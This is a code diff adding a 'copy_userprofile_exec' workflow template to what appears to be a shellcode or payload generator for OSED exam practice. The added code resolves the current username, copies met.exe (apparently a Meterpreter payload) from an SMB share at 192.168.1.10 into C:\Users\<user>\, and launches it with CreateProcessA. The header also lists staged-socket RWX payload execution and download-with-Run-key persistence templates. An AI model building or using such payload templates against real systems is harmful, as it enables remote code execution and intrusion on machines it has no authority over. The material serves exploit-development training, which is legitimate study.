@@ -27,6 +27,8 @@ Reference workflows:
     MoveFileA + CreateProcessA
   - staged_socket: WSAStartup + WSASocketA + connect + recv into
     VirtualAlloc'd RWX memory + CreateThread (staged payload execution)
+  - copy_userprofile_exec: GetUserNameA + lstrcatA + CopyFileExA +
+    CreateProcessA (OSED exam pattern with dynamic user path)
   - download_persist: URLDownloadToFileA + RegOpenKeyExA + RegSetValueExA
     (download + HKCU Run key persistence in one workflow)
 """
@@ -3285,4 +3287,125 @@ class IRUrlDownloadMoveExecTemplate(WorkflowTemplate):
             ("Staging path (URLDownloadToFileA)", staging),
             ("Final path (MoveFileA + WinExec)", dst),
             ("Downloads, moves, then executes", ""),
+        ]
+
+
+# ---------------------------------------------------------------------------
+# Copy to user profile + CreateProcessA workflow (OSED exam pattern)
+# ---------------------------------------------------------------------------
+
+
+def build_copy_userprofile_exec_workflow(
+    src_path: str = r"\\192.168.1.10\share\met.exe",
+    path_prefix: str = r"C:\Users" + "\\",
+    path_suffix: str = r"\met.exe",
+    exit_strategy: ExitStrategy = ExitStrategy.TERMINATE_PROCESS,
+) -> Workflow:
+    """Build the copy_userprofile_exec reference workflow.
+
+    GetUserNameA -> lstrcpyA/lstrcatA to build C:\\Users\\<user>\\met.exe ->
+    CopyFileExA(smb_src, dest, NULL, NULL, NULL, 0) ->
+    CreateProcessA(NULL, dest, ..., &si, &pi) ->
+    TerminateProcess(-1, 0)
+
+    Matches the OSED exam pattern: dynamic user path resolution,
+    CopyFileExA with 6 arguments, and CreateProcessA with full
+    STARTUPINFOA/PROCESS_INFORMATION structs.
+    """
+    success, fail = _make_exit_blocks(exit_strategy)
+    entry, build_path = _username_path_entry_blocks(path_prefix, path_suffix)
+    return Workflow(
+        name="ir_copy_userprofile_exec",
+        blocks=(
+            entry,
+            build_path,
+            Block("use_path", (
+                ConstructString("src_path", src_path),
+                CallAPI(
+                    "CopyFileExA",
+                    arguments=(
+                        AddressOf("src_path"),
+                        AddressOf("dest_path_buf"),
+                        Immediate(0),  # lpProgressRoutine = NULL
+                        Immediate(0),  # lpData = NULL
+                        Immediate(0),  # pbCancel = NULL
+                        Immediate(0),  # dwCopyFlags = 0
+                    ),
+                    result="copy_ret",
+                ),
+                Compare(
+                    "copy_ret",
+                    SuccessPredicate.NONZERO,
+                    true_block="run_payload",
+                    false_block="fail",
+                ),
+            )),
+            Block("run_payload", (
+                AllocateStruct("si", "STARTUPINFOA"),
+                AllocateStruct("pi", "PROCESS_INFORMATION"),
+                ZeroStruct("si"),
+                WriteStructField("si", "cb", Immediate(0x44)),
+                ZeroStruct("pi"),
+                CallAPI(
+                    "CreateProcessA",
+                    arguments=(
+                        Immediate(0),               # lpApplicationName = NULL
+                        AddressOf("dest_path_buf"),  # lpCommandLine
+                        Immediate(0),               # lpProcessAttributes = NULL
+                        Immediate(0),               # lpThreadAttributes = NULL
+                        Immediate(0),               # bInheritHandles = FALSE
+                        Immediate(0),               # dwCreationFlags = 0
+                        Immediate(0),               # lpEnvironment = NULL
+                        Immediate(0),               # lpCurrentDirectory = NULL
+                        AddressOf("si"),            # lpStartupInfo
+                        AddressOf("pi"),            # lpProcessInformation
+                    ),
+                    result="cpa_ret",
+                ),
+                Compare(
+                    "cpa_ret",
+                    SuccessPredicate.NONZERO,
+                    true_block="success",
+                    false_block="fail",
+                ),
+            )),
+            success,
+            fail,
+        ),
+        entry="entry",
+    )
+
+
+class IRCopyUserprofileExecTemplate(WorkflowTemplate):
+    """IR-backed copy_userprofile_exec template (OSED exam pattern).
+
+    GetUserNameA + lstrcatA + CopyFileExA + CreateProcessA + TerminateProcess.
+    """
+
+    def __init__(self) -> None:
+        super().__init__(build_copy_userprofile_exec_workflow())
+
+    def _resolve_workflow(self, config: TemplateConfig) -> Workflow:
+        exit_str = config.exit_strategy
+        if exit_str == "exit_process":
+            exit_str = "terminate_process"
+        strategy = _parse_exit_strategy(exit_str)
+        return build_copy_userprofile_exec_workflow(
+            src_path=config.src_path or r"\\192.168.1.10\share\met.exe",
+            path_prefix=config.path_prefix or r"C:\Users" + "\\",
+            path_suffix=config.path_suffix or r"\met.exe",
+            exit_strategy=strategy,
+        )
+
+    def cheatsheet(self, config: TemplateConfig) -> list[tuple[str, str]]:
+        src = config.src_path or r"\\192.168.1.10\share\met.exe"
+        prefix = config.path_prefix or r"C:\Users" + "\\"
+        suffix = config.path_suffix or r"\met.exe"
+        return [
+            ("SMB source path", src),
+            ("Destination pattern", f"{prefix}<username>{suffix}"),
+            ("Uses GetUserNameA (advapi32.dll)", ""),
+            ("Uses CopyFileExA (6 args)", ""),
+            ("Uses CreateProcessA (10 args, STARTUPINFOA/PROCESS_INFORMATION)", ""),
+            ("Exit: TerminateProcess(-1, 0)", ""),
         ]
